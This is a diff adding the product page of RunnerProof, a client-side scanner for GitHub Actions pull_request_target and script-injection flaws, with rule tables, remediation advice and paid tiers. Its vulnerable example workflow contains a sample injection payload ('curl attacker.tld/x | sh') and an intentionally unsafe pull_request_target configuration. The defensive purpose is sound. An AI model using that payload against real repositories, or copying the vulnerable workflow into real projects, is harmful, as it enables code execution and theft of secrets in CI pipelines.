@@ -1,0 +1,391 @@
+<!doctype html>
+<html lang="en">
+  <head>
+    <meta charset="utf-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1" />
+    <title>Free pull_request_target &amp; Script Injection RCE Checker for GitHub Actions (0 Upload) | RunnerProof</title>
+    <meta
+      name="description"
+      content="Audit .github/workflows/*.yml for pull_request_target Pwn Request RCE, untrusted PR head checkout, ${{ github.event.* }} script injection, $GITHUB_ENV/$GITHUB_PATH poisoning, and write-all tokens directly in your browser. 0 bytes uploaded."
+    />
+    <link rel="canonical" href="https://runnerproof.oriancy.com/pull-request-target-rce-checker.html" />
+    <meta property="og:type" content="website" />
+    <meta property="og:url" content="https://runnerproof.oriancy.com/pull-request-target-rce-checker.html" />
+    <meta
+      property="og:title"
+      content="Free pull_request_target &amp; Script Injection RCE Checker for GitHub Actions (0 Upload)"
+    />
+    <meta
+      property="og:description"
+      content="Detect pull_request_target + PR head checkout RCE (GHA011), workflow_run artifact RCE (GHA012), and ${{ github.event.* }} shell injection (GHA013) locally with 0 uploads and 0 GitHub OAuth."
+    />
+    <link rel="icon" type="image/svg+xml" href="/favicon.svg" />
+    <link rel="stylesheet" href="/styles.css" />
+    <script type="application/ld+json">
+      {
+        "@context": "https://schema.org",
+        "@type": "WebApplication",
+        "name": "RunnerProof pull_request_target & Script Injection RCE Checker",
+        "url": "https://runnerproof.oriancy.com/pull-request-target-rce-checker.html",
+        "applicationCategory": "SecurityApplication",
+        "operatingSystem": "Any (Browser / Node.js 20+ CLI)",
+        "description": "100% client-side, zero-upload GitHub Actions security scanner for pull_request_target Pwn Request RCE (GHA011), workflow_run artifact execution (GHA012), ${{ github.event.* }} script injection (GHA013), and $GITHUB_ENV/$GITHUB_PATH poisoning (GHA014-GHA015).",
+        "offers": [
+          { "@type": "Offer", "name": "Free Browser RCE Checker", "price": "0", "priceCurrency": "USD" },
+          { "@type": "Offer", "name": "RunnerProof Pro — Solo CI/CD Auditor & CLI", "price": "49", "priceCurrency": "USD" },
+          { "@type": "Offer", "name": "RunnerProof Team — Org CI/CD Auditor & CRA/SOC 2 Pack", "price": "99", "priceCurrency": "USD" }
+        ],
+        "publisher": {
+          "@type": "Organization",
+          "name": "Oriancy (Sébastien Borne — EI)",
+          "url": "https://oriancy.com/"
+        }
+      }
+    </script>
+    <script type="application/ld+json">
+      {
+        "@context": "https://schema.org",
+        "@type": "FAQPage",
+        "mainEntity": [
+          {
+            "@type": "Question",
+            "name": "Why is pull_request_target combined with actions/checkout of the PR head an instant RCE?",
+            "acceptedAnswer": {
+              "@type": "Answer",
+              "text": "Unlike pull_request, the pull_request_target trigger runs in the security context of the base repository with repository secrets and a write-capable GITHUB_TOKEN. Checking out github.event.pull_request.head.sha or github.event.pull_request.head.ref and running build scripts, linters, or npm/Makefile targets executes attacker-controlled code from a fork with full repository privileges."
+            }
+          },
+          {
+            "@type": "Question",
+            "name": "How do I fix ${{ github.event.* }} script injection in GitHub Actions run steps?",
+            "acceptedAnswer": {
+              "@type": "Answer",
+              "text": "Never interpolate untrusted expressions like github.event.pull_request.title, issue.body, comment.body, or github.head_ref directly inside a run: shell script. Pass them through a step-level env: variable (for example PR_TITLE: ${{ github.event.pull_request.title }}) and reference the variable double-quoted as \"$PR_TITLE\" inside the shell command."
+            }
+          },
+          {
+            "@type": "Question",
+            "name": "What is the safest alternative when a workflow must comment on a fork PR or apply labels?",
+            "acceptedAnswer": {
+              "@type": "Answer",
+              "text": "Split the pipeline into two workflows: run untrusted build and test steps inside an unprivileged pull_request workflow with contents: read and zero secrets, upload a strictly validated data-only artifact (such as a JSON number or label name), and trigger a separate workflow_run workflow that reads the artifact as data without ever checking out or executing fork code."
+            }
+          },
+          {
+            "@type": "Question",
+            "name": "Does this pull_request_target checker upload my private workflow YAML to a server?",
+            "acceptedAnswer": {
+              "@type": "Answer",
+              "text": "No. The entire 32-rule deterministic YAML AST scanner (runnerproof-bundle.js) executes locally in browser memory with 0 bytes uploaded, 0 outbound requests during scanning, and 0 GitHub App OAuth tokens required."
+            }
+          }
+        ]
+      }
+    </script>
+  </head>
+  <body data-default-example="pwnRequest">
+    <header class="site-header">
+      <div class="wrap header-inner">
+        <a class="brand" href="/">
+          <img src="/favicon.svg" alt="RunnerProof logo" width="28" height="28" />
+          <span>RunnerProof</span>
+        </a>
+        <nav class="top-nav" aria-label="Primary">
+          <a href="/">Scanner</a>
+          <a href="/github-actions-security-scanner.html">32 Rules</a>
+          <a href="/github-actions-sha-pinning-checker.html">SHA &amp; IOCs</a>
+          <a href="/pull-request-target-rce-checker.html">PR Target RCE</a>
+          <a href="/eu-cra-cicd-compliance-2026.html">EU CRA / SOC 2</a>
+          <a href="/support.html">Support</a>
+        </nav>
+      </div>
+    </header>
+
+    <main class="wrap">
+      <span class="kicker">Pwn Request RCE · Script Injection · GHA011–GHA016 · 0 Bytes Uploaded</span>
+      <h1>Free <code>pull_request_target</code> &amp; Script Injection RCE Checker for GitHub Actions (0 Upload)</h1>
+      <p class="lead">
+        Paste or drop any private <code>.github/workflows/*.yml</code> file to detect
+        <strong><code>pull_request_target</code> PR head checkout RCE (GHA011)</strong>,
+        <strong><code>workflow_run</code> untrusted artifact execution (GHA012)</strong>,
+        <strong><code>${{ github.event.* }}</code> shell injection (GHA013)</strong>, and
+        <strong><code>$GITHUB_ENV</code> / <code>$GITHUB_PATH</code> poisoning (GHA014–GHA015)</strong>—100% locally in
+        your browser with zero uploads and zero GitHub OAuth.
+      </p>
+
+      <div class="trust-bar" aria-label="Security guarantees">
+        <span class="trust-pill">0 bytes uploaded</span>
+        <span class="trust-pill">0 network requests during scan</span>
+        <span class="trust-pill">CWE-94 · CWE-78 · CWE-74 · CWE-426</span>
+        <span class="trust-pill">EU CRA Art. 14 · SOC 2 CC8.1 · SLSA v1.0</span>
+      </div>
+
+      <section id="scanner" class="scanner-shell" aria-label="Interactive pull_request_target and script injection RCE checker">
+        <div class="example-row">
+          <button type="button" class="btn btn-secondary btn-sm" data-example="pwnRequest">
+            Load pull_request_target + Script Injection RCE Example
+          </button>
+          <button type="button" class="btn btn-secondary btn-sm" data-example="supplyChainIoc">
+            Load Supply-Chain IOC Example (tj-actions / reviewdog)
+          </button>
+          <button type="button" class="btn btn-secondary btn-sm" data-example="hardenedClean">
+            Load Hardened Clean PR Workflow (0 findings)
+          </button>
+        </div>
+
+        <div id="drop-zone" class="drop-zone">
+          <div>
+            <strong>Drop one or more <code>.github/workflows/*.yml</code> files</strong> or paste YAML below.
+            Verified 0 outbound requests in DevTools Network tab.
+          </div>
+          <label class="btn btn-secondary btn-sm" for="workflow-file-input">
+            Choose YAML file(s)
+            <input id="workflow-file-input" type="file" accept=".yml,.yaml" multiple hidden />
+          </label>
+        </div>
+
+        <div style="margin-bottom:8px;">
+          <label for="filename-input" class="finding-meta" style="display:block;margin-bottom:4px;">Workflow path</label>
+          <input
+            id="filename-input"
+            class="pro-input"
+            type="text"
+            value=".github/workflows/pr-labeler.yml"
+            style="width:100%;max-width:420px;"
+          />
+        </div>
+
+        <label for="yaml-input" class="finding-meta" style="display:block;margin-bottom:4px;">Workflow YAML</label>
+        <textarea id="yaml-input" class="yaml-input" spellcheck="false" aria-label="GitHub Actions workflow YAML"></textarea>
+
+        <div class="scanner-actions">
+          <div style="display:flex;flex-wrap:wrap;gap:8px;">
+            <button id="run-scan-btn" type="button" class="btn btn-primary">Check for Pwn Requests &amp; RCE (Local)</button>
+            <button id="copy-diff-btn" type="button" class="btn btn-secondary">Copy Hardened YAML Diff</button>
+            <button id="download-json-btn" type="button" class="btn btn-secondary">Download JSON Summary</button>
+          </div>
+          <span class="finding-meta">Deterministic YAML AST · 32 Rules · WebCrypto SHA-256</span>
+        </div>
+
+        <div id="scan-results" aria-live="polite" style="margin-top:16px;"></div>
+
+        <h3 style="margin-top:22px;">Offline Hardened YAML Patch (Unified Diff)</h3>
+        <p id="diff-meta" class="finding-meta" style="margin:0 0 8px;"></p>
+        <pre id="yaml-diff-output" class="diff-block"></pre>
+      </section>
+
+      <h2>Pwn Request, Script Injection &amp; Runner Poisoning Rules Checked</h2>
+      <p>
+        RunnerProof inspects both direct RCE primitives (<code>GHA011–GHA016</code>) and the privilege amplifiers
+        (<code>GHA018</code>, <code>GHA019</code>, <code>GHA027</code>) that turn a fork pull request into a full
+        repository or cloud account takeover.
+      </p>
+      <div class="table-scroll">
+        <table class="data-table">
+          <thead>
+            <tr>
+              <th>Rule</th>
+              <th>Severity</th>
+              <th>Attack Primitive &amp; Exploit Path</th>
+              <th>CWE</th>
+              <th>Safe Remediation Pattern</th>
+            </tr>
+          </thead>
+          <tbody>
+            <tr>
+              <td><code>GHA011</code></td>
+              <td><span class="badge badge-error">error</span></td>
+              <td>
+                <strong><code>pull_request_target</code> + untrusted PR head checkout (Pwn Request RCE)</strong><br />
+                <span class="finding-meta">Checks out <code>github.event.pull_request.head.sha</code> or <code>head.ref</code> inside a privileged base-repo context holding secrets and write tokens.</span>
+              </td>
+              <td><code>CWE-94</code></td>
+              <td>Use unprivileged <code>pull_request</code> trigger, or split untrusted execution from privileged commenting via <code>workflow_run</code>.</td>
+            </tr>
+            <tr>
+              <td><code>GHA012</code></td>
+              <td><span class="badge badge-error">error</span></td>
+              <td>
+                <strong>Privileged <code>workflow_run</code> downloads or executes untrusted artifacts</strong><br />
+                <span class="finding-meta">Downloads fork-produced artifacts (<code>actions/download-artifact</code>, <code>gh run download</code>) and executes scripts or evaluates untrusted files on the default branch.</span>
+              </td>
+              <td><code>CWE-94</code></td>
+              <td>Parse downloaded artifacts strictly as inert data (validated JSON/integers), never source or execute files from them.</td>
+            </tr>
+            <tr>
+              <td><code>GHA013</code></td>
+              <td><span class="badge badge-error">error</span></td>
+              <td>
+                <strong>Script injection via untrusted <code>${{ github.event.* }}</code> in <code>run:</code></strong><br />
+                <span class="finding-meta">Direct shell interpolation of <code>pull_request.title</code>, <code>pull_request.body</code>, <code>issue.title</code>, <code>comment.body</code>, <code>review.body</code>, <code>head_ref</code>, or <code>commits.*.message</code>.</span>
+              </td>
+              <td><code>CWE-78</code></td>
+              <td>Bind the expression to a step <code>env:</code> variable and reference it double-quoted (<code>"$PR_TITLE"</code>) in the shell.</td>
+            </tr>
+            <tr>
+              <td><code>GHA014</code></td>
+              <td><span class="badge badge-error">error</span></td>
+              <td>
+                <strong>Unvalidated write to <code>$GITHUB_ENV</code> (environment poisoning)</strong><br />
+                <span class="finding-meta">Writing attacker-controlled or multiline values to <code>$GITHUB_ENV</code> allows injecting <code>NODE_OPTIONS</code>, <code>LD_PRELOAD</code>, or <code>BASH_ENV</code> into later steps.</span>
+              </td>
+              <td><code>CWE-74</code></td>
+              <td>Never write untrusted PR metadata to <code>$GITHUB_ENV</code>; use randomized heredoc delimiters and strict variable allowlists.</td>
+            </tr>
+            <tr>
+              <td><code>GHA015</code></td>
+              <td><span class="badge badge-error">error</span></td>
+              <td>
+                <strong>Unvalidated write to <code>$GITHUB_PATH</code> (PATH hijacking)</strong><br />
+                <span class="finding-meta">Prepending untrusted expressions or PR workspace folders to <code>$GITHUB_PATH</code> shadows <code>git</code>, <code>node</code>, <code>npm</code>, or <code>curl</code>.</span>
+              </td>
+              <td><code>CWE-426</code></td>
+              <td>Only add verified absolute paths owned by the runner/root to <code>$GITHUB_PATH</code>.</td>
+            </tr>
+            <tr>
+              <td><code>GHA016</code></td>
+              <td><span class="badge badge-warning">warning</span></td>
+              <td>
+                <strong>Cache poisoning on privileged or untrusted triggers</strong><br />
+                <span class="finding-meta"><code>actions/cache</code> on <code>pull_request_target</code> / <code>workflow_run</code> or broad <code>restore-keys</code> lets fork PRs poison caches read by default-branch builds.</span>
+              </td>
+              <td><code>CWE-494</code></td>
+              <td>Use <code>actions/cache/restore</code> (read-only) on untrusted triggers and key strictly on lockfile hashes.</td>
+            </tr>
+            <tr>
+              <td><code>GHA018</code> / <code>GHA019</code></td>
+              <td><span class="badge badge-error">error</span></td>
+              <td>
+                <strong><code>permissions: write-all</code> or high-risk write scopes on PR triggers</strong><br />
+                <span class="finding-meta">Grants <code>contents: write</code>, <code>packages: write</code>, <code>actions: write</code>, or <code>deployments: write</code> during untrusted PR runs.</span>
+              </td>
+              <td><code>CWE-250</code> / <code>CWE-269</code></td>
+              <td>Declare top-level <code>permissions: { contents: read }</code> and isolate any required write scope to a single minimal job.</td>
+            </tr>
+            <tr>
+              <td><code>GHA027</code></td>
+              <td><span class="badge badge-error">error</span></td>
+              <td>
+                <strong>Self-hosted runner exposed to untrusted pull requests</strong><br />
+                <span class="finding-meta">Fork PR code executing on persistent self-hosted runners can pivot into VPC networks, cloud metadata services, and cached credentials.</span>
+              </td>
+              <td><code>CWE-250</code></td>
+              <td>Run untrusted PR workflows exclusively on ephemeral GitHub-hosted runners (<code>ubuntu-latest</code>).</td>
+            </tr>
+          </tbody>
+        </table>
+      </div>
+
+      <h2>Before &amp; After: Fixing <code>pull_request_target</code> + Script Injection Safely</h2>
+      <p>
+        Vulnerable pattern (triggers <code>GHA011</code>, <code>GHA013</code>, <code>GHA018</code>): checking out the
+        fork head and interpolating <code>${{ github.event.pull_request.title }}</code> directly in <code>run:</code>.
+      </p>
+      <pre class="code-block"># VULNERABLE: Attacker PR title `"; curl attacker.tld/x | sh #` achieves RCE with secrets
+on:
+  pull_request_target:
+    types: [opened, synchronize]
+permissions: write-all
+jobs:
+  check:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v4
+        with:
+          ref: ${{ github.event.pull_request.head.sha }}
+      - run: echo "Checking PR: ${{ github.event.pull_request.title }}"</pre>
+
+      <p>
+        Hardened pattern (0 findings across all 32 rules): unprivileged <code>pull_request</code> trigger, top-level
+        read-only permissions, 40-char SHA pinning with <code>persist-credentials: false</code>, and shell-safe
+        <code>env:</code> binding.
+      </p>
+      <pre class="code-block"># HARDENED: Unprivileged trigger, 40-char SHA pin, read-only token, env-isolated PR metadata
+on:
+  pull_request:
+    branches: [main]
+permissions:
+  contents: read
+concurrency:
+  group: ${{ github.workflow }}-${{ github.ref }}
+  cancel-in-progress: true
+jobs:
+  check:
+    runs-on: ubuntu-latest
+    timeout-minutes: 15
+    steps:
+      - uses: actions/checkout@11bd71901bbe5b1630ceea73d27597364c9af683 # v4.2.2
+        with:
+          persist-credentials: false
+      - name: Inspect PR title safely
+        env:
+          PR_TITLE: ${{ github.event.pull_request.title }}
+        run: printf 'Checking PR: %s\n' "$PR_TITLE"</pre>
+
+      <h2>Block Pwn Requests Automatically on Every Pull Request (CLI + SARIF Gate)</h2>
+      <p>
+        Use the browser checker above for instant zero-upload triage. To block <code>pull_request_target</code> RCE,
+        script injection, and mutable SHA regressions across every repository in CI—with local
+        <code>git ls-remote</code> SHA auto-pinning, SARIF 2.1.0 GitHub Code Scanning alerts, and signed SOC 2 / EU
+        CRA auditor dossiers—get <code>runnerproof-cli</code> for a single one-time payment (no subscription):
+      </p>
+      <div class="cta-row">
+        <a class="btn btn-primary" href="https://buy.polar.sh/polar_cl_R1Dv8vy1a8cYwpaF0p3oyocRHiqEk0jpfm6Cu1Jpv4n">
+          Buy RunnerProof Solo CLI ($49 One-Time)
+        </a>
+        <a class="btn btn-secondary" href="https://buy.polar.sh/polar_cl_0hOgebsvGIL4pPcvVWDS0m5LC7EIFxrVRcalc416Y0j">
+          Buy RunnerProof Team &amp; CRA/SOC 2 Pack ($99 One-Time)
+        </a>
+      </div>
+
+      <h2>Frequently Asked Questions</h2>
+      <div class="card">
+        <h3>Why is <code>pull_request_target</code> + PR head checkout an instant RCE?</h3>
+        <p>
+          <code>pull_request_target</code> executes in the base repository's context with repository secrets and a
+          write-capable <code>GITHUB_TOKEN</code>. Checking out <code>github.event.pull_request.head.sha</code> or
+          <code>head.ref</code> and running build, lint, or test commands executes attacker-controlled code from an
+          untrusted fork with full repository privileges.
+        </p>
+        <h3>How do I fix <code>${{ github.event.* }}</code> script injection?</h3>
+        <p>
+          Move the expression out of <code>run:</code> into a step-level <code>env:</code> block (for example
+          <code>PR_TITLE: ${{ github.event.pull_request.title }}</code>) and reference it double-quoted as
+          <code>"$PR_TITLE"</code> inside the shell script so the shell never parses metacharacters.
+        </p>
+        <h3>What if I still need to comment on a fork PR or apply labels?</h3>
+        <p>
+          Split untrusted builds into an unprivileged <code>pull_request</code> workflow with
+          <code>contents: read</code> and zero secrets, upload a strictly validated data-only artifact, and use a
+          separate <code>workflow_run</code> workflow that posts the comment without executing any fork code.
+        </p>
+        <h3>Does RunnerProof upload my private workflows when scanning?</h3>
+        <p style="margin-bottom:0;">
+          No. All 32 deterministic rules run 100% locally in browser memory via <code>runnerproof-bundle.js</code>
+          (0 bytes uploaded, 0 outbound requests during scanning, 0 GitHub App OAuth).
+        </p>
+      </div>
+    </main>
+
+    <footer class="site-footer">
+      <div class="wrap footer-row">
+        <div>
+          Sébastien Borne — EI (d/b/a <a href="https://oriancy.com/">Oriancy</a>) · SIREN 889 882 015 · Saint-Symphorien-d'Ozon, 69360, France ·
+          <a href="mailto:support@oriancy.com">support@oriancy.com</a>
+        </div>
+        <div class="footer-links">
+          <a href="/">Scanner</a>
+          <a href="/github-actions-security-scanner.html">32 Rules</a>
+          <a href="/github-actions-sha-pinning-checker.html">SHA Pinning</a>
+          <a href="/eu-cra-cicd-compliance-2026.html">EU CRA / SOC 2</a>
+          <a href="/privacy.html">Privacy</a>
+          <a href="/support.html">Support</a>
+          <a href="/llms.txt">llms.txt</a>
+        </div>
+      </div>
+    </footer>
+
+    <script src="/runnerproof-bundle.js"></script>
+    <script src="/scanner-ui.js"></script>
+  </body>
+</html>
